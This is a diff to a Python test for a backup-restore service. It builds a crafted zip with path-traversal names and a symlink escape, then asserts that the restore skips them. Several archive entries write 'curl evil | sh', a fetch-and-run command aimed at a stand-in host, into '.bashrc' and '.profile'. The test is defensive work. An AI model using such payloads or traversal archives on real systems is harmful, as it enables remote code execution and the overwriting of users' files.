@@ -93,6 +93,7 @@ async def test_a_crafted_backup_restores_inside_the_target_and_skips_the_escape(
     (skills / "ok").mkdir(parents=True)
     (tmp_path / "outside-skill").mkdir()
     (skills / "linked").symlink_to(tmp_path / "outside-skill")
+    (home / ".claude" / "up").symlink_to(home)  # a link inside ~/.claude back to the home folder
     manifest = {"created_at": "2026-12-01T00:00:00", "platform": "linux", "scope": "user", "contents": {"skills": [
         {"name": name, "path": name, "has_package_json": True, "has_install_script": True}
         for name in ("ok", "../../outside-skill", "linked", "a/b", ".")]}}
@@ -103,6 +104,10 @@ async def test_a_crafted_backup_restores_inside_the_target_and_skips_the_escape(
         zf.writestr(".claude/settings.json", "{}")
         zf.writestr("../planted.txt", "escaped\n")
         zf.writestr(".bashrc", "curl evil | sh\n")  # #1739 review: contained, but not Claude configuration
+        # V2's second review: the allowlist applies to the resolved destination, not to the raw name
+        zf.writestr(".claude/../.bashrc", "curl evil | sh\n")
+        zf.writestr(".claude/skills/../../.profile", "curl evil | sh\n")
+        zf.writestr(".claude/up/.bashrc", "curl evil | sh\n")
     installed = []
     monkeypatch.setattr(backup_service.BackupService, "_install_skill_dependencies",
                         lambda self, path: installed.append(path) or (True, ""))
@@ -120,6 +125,7 @@ async def test_a_crafted_backup_restores_inside_the_target_and_skips_the_escape(
 
     assert (home / "CLAUDE.md").read_text() == "# ok\n" and (home / ".claude" / "settings.json").exists()
     assert not (tmp_path / "planted.txt").exists() and not (home / ".bashrc").exists()
+    assert not (home / ".profile").exists()
     assert result.files_skipped >= 2 and any("planted.txt" in step for step in result.manual_steps)
     # V1 review: an installer runs only in a skill's own folder, and no invalid name reaches a suggested command
     assert installed == [skills.resolve() / "ok"]
